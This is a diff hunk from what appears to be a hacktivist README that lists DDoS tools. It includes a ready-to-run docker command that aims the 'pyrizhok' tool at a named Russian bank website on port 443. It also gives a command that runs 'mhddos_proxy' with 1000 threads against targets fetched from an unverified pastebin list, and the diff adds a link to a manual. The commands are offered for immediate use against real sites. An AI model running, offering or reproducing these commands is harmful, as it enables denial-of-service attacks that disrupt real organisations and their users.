@@ -28,7 +28,7 @@ Mirror: [📓 Digital Combatant Cyber War](https://t.me/ITArMOfUKEnG100/275)
 
 ```docker run --rm -it pocketsunflower/pyrizhok:latest https://www.banki.ru 443 TCP```
 
-- https://github.com/users/porthole-ascend-cinnamon/packages/container/package/mhddos_proxy - takes dynamic targets from pastebin list (please check IPs before adding, pastebin owner is not verified - use ip resolver services on each ip)
+- https://github.com/users/porthole-ascend-cinnamon/packages/container/package/mhddos_proxy - takes dynamic targets from pastebin list (please check IPs before adding, pastebin owner is not verified - use ip resolver services on each ip) [❓мануал](https://telegra.ph/MHDDoS-Proxy-03-13)
 
 ```docker run -it --rm --pull always ghcr.io/porthole-ascend-cinnamon/mhddos_proxy:latest -c https://pastebin.com/raw/vLN81LDa -t 1000 --debug```
 
